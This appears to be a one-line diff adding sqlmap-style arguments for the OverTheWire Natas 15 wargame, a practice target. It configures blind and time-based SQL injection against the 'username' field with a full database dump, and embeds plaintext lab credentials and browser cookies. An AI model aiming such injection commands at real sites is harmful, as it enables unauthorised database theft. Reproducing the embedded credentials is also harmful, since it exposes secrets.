@@ -1,0 +1,1 @@
+-u "http://natas15.natas.labs.overthewire.org:80/index.php" --data="username=natas16" --level=3 --risk=2 --dbms="MySQL 5.0.12" --technique=BT --time-sec=8 --os="linux" --dump --auth-type=Basic --auth-cred=natas15:SdqIqBsFcz3yotlNYErZSZwblkm0lrvx -p username  --batch --cookie="_ga_RD0K2239G0=GS2.1.s1775560494$o5$g0$t1775560502$j52$l0$h0;_ga=GA1.1.79341682.1774402966"
